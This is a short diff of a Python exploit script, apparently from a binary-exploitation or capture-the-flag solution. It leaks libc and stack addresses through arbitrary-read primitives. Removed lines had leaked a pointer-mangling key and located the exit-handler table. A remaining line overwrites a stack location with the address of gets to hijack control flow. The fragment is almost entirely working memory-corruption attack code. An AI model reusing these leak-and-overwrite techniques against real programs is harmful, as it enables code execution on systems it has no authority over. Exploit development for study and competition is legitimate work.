@@ -92,11 +92,6 @@ def main():
     log.info(f"Libc: {hex(libc.address)}")
     _stack = _leak(libc.sym['environ'])
     log.info(f"Stack: {hex(_stack)}")
-    _key_addr = libc.address - 0x2890
-    _key = _leak(_key_addr)
-    log.info(f"Key: {hex(_key)}")
-    _exit_funcs_addr = libc.address + 0x204fc0
-    log.info(f"Exitfuncs: {hex(_exit_funcs_addr)}")
     
     _write(_stack - 0x180, hex(libc.sym['gets']).encode())
 
